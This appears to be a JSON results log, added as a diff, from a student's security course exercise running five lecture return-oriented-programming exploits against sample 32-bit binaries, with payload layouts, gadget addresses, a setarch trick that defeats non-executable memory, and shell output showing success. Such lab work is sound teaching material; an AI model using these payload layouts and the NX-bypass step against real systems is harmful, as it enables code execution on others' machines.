@@ -1,0 +1,134 @@
+{
+  "date_local": "2026-12-17",
+  "description": "Native Ubuntu/WSL2 follow-up performed interactively by Chen Xin for all five lecture ROP cases.",
+  "environment": {
+    "platform": "Ubuntu on WSL2, x86_64 host executing original 32-bit ELF samples through the native Linux kernel",
+    "terminal": "Windows Terminal / Ubuntu WSL",
+    "libc_version_output": "ldd (Ubuntu GLIBC 2.43-2ubuntu2.7) 2.43",
+    "python": "3.14.4",
+    "pwntools": "4.15.1",
+    "virtualenv": "~/ex2a-venv",
+    "source": "extracted final EX2A archive under ~/ex2a-final"
+  },
+  "cases": [
+    {
+      "case": "ret2text",
+      "result": "PASS_NATIVE",
+      "payload_len": 116,
+      "script": "/tmp/my_ret2text.py",
+      "target": "./ret2text/ret2text",
+      "launch": "pwntools process, no compatibility flag",
+      "observed_output_lines": [
+        "There is something amazing here, do you know anything?",
+        "Maybe I will tell you next time !$ echo HELLO_FROM_MY_RET2TEXT",
+        "HELLO_FROM_MY_RET2TEXT",
+        "$ pwd",
+        "/home/chenxin/ex2a-final/陈新_202628007329018_EX2A/陈新_202628007329018_ex2A_src",
+        "$ whoami",
+        "chenxin",
+        "$ exit",
+        "[*] Got EOF while reading in interactive"
+      ],
+      "exit_code_numeric": null,
+      "note": "Interactive native shell accepted echo, pwd, whoami and exit. Numeric child status was not printed by the interactive pwntools run.",
+      "screenshot": "ret2text_success.png"
+    },
+    {
+      "case": "ret2shellcode",
+      "result": "PASS_NATIVE_WITH_READ_IMPLIES_EXEC",
+      "payload_len": 116,
+      "shellcode_len": 25,
+      "target": "./ret2shellcode/ret2shellcode",
+      "default_kernel_result": {
+        "launch": "pwntools process, no compatibility flag",
+        "captured_output": "No system for you this time !!!\nbye bye ~",
+        "child_exit_code": -11,
+        "maps": {
+          "0804a000-0804b000": "rw-p (buf2 not executable)",
+          "heap": "rw-p",
+          "stack": "rwxp"
+        },
+        "diagnosis": "Native modern kernel enforces NX on the .bss page; return to buf2 faults on instruction fetch."
+      },
+      "passing_command": "python /tmp/my_ret2shellcode_native.py",
+      "passing_launch": "pwntools process(['setarch', 'i386', '-X', './ret2shellcode/ret2shellcode'])",
+      "maps_under_setarch_X": {
+        "0804a000-0804b000": "rwxp",
+        "heap": "rwxp",
+        "stack": "rwxp"
+      },
+      "observed_output_lines": [
+        "payload length = 116",
+        "return target  = 0x804a080",
+        "========== captured output ==========",
+        "No system for you this time !!!",
+        "bye bye ~HELLO_FROM_MY_SHELLCODE",
+        "/home/chenxin/ex2a-final/陈新_202628007329018_EX2A/陈新_202628007329018_ex2A_src",
+        "chenxin",
+        "=====================================",
+        "child exit code = 0"
+      ],
+      "child_exit_code": 0,
+      "note": "setarch -X turns on the kernel's READ_IMPLIES_EXEC personality for the target. Neither the ELF nor the payload is modified. The original 25-byte execve shellcode then runs natively in buf2.",
+      "screenshot": "ret2shellcode_success.png"
+    },
+    {
+      "case": "ret2syscall",
+      "result": "PASS_NATIVE",
+      "payload_len": 144,
+      "script": "/tmp/my_ret2syscall_native.py",
+      "target": "./ret2syscall/rop",
+      "launch": "pwntools process, no compatibility flag",
+      "gadget_chain_addresses": ["0x080bb196", "0x0806eb91", "0x0806eb6a", "0x08049421"],
+      "observed_output_lines": [
+        "This time, no system() and NO SHELLCODE!!!",
+        "What do you plan to do?",
+        "HELLO_FROM_MY_SYSSCALL",
+        "/home/chenxin/ex2a-final/陈新_202628007329018_EX2A/陈新_202628007329018_ex2A_src",
+        "chenxin",
+        "child exit code = 0"
+      ],
+      "child_exit_code": 0,
+      "note": "The echoed marker spelling SYSSCALL is exactly the string sent in the learner script.",
+      "screenshot": "ret2syscall_success.png"
+    },
+    {
+      "case": "ret2libc1",
+      "result": "PASS_NATIVE",
+      "payload_len": 124,
+      "script": "/tmp/my_ret2libc1_native.py",
+      "target": "./ret2libc1/ret2libc1",
+      "launch": "pwntools process, no compatibility flag",
+      "layout": "lecture slide-47 layout without an extra ret: A*112 + system@plt + 0xcccccccc + /bin/sh",
+      "observed_output_lines": [
+        "RET2LIBC >_<",
+        "HELLO_FROM_MY_RET2LIBC1",
+        "/home/chenxin/ex2a-final/陈新_202628007329018_EX2A/陈新_202628007329018_ex2A_src",
+        "chenxin",
+        "child exit code = -11"
+      ],
+      "child_exit_code": -11,
+      "note": "Shell commands completed before exit. After exit, system returned to the intentional placeholder 0xcccccccc, producing SIGSEGV(-11) after the objective was already achieved. Native glibc 2.43 accepted the unmodified slide layout.",
+      "screenshot": "ret2libc1_success.png"
+    },
+    {
+      "case": "ret2libc2",
+      "result": "PASS_NATIVE",
+      "payload_len": 136,
+      "script": "/tmp/my_ret2libc2_native.py",
+      "target": "./ret2libc2/ret2libc2",
+      "launch": "pwntools process, no compatibility flag",
+      "layout": "slide-54 primary scheme: a*112 + gets@plt + pop_ebx_ret + buf2 + system@plt + 0xdeadbeef + buf2, followed by second input /bin/sh",
+      "observed_output_lines": [
+        "Something surprise here, but I don't think it will work.",
+        "What do you think ?HELLO_FROM_MY_RET2LIBC2",
+        "/home/chenxin/ex2a-final/陈新_202628007329018_EX2A/陈新_202628007329018_ex2A_src",
+        "chenxin",
+        "child exit code = -11"
+      ],
+      "child_exit_code": -11,
+      "note": "Native glibc 2.43 succeeded with the pop-ebx stack balancing chain. The prompt string has no trailing newline, so the echoed marker immediately follows the question mark. After shell exit, system returned to placeholder 0xdeadbeef and faulted as expected.",
+      "screenshot": "ret2libc2_success.png"
+    }
+  ]
+}
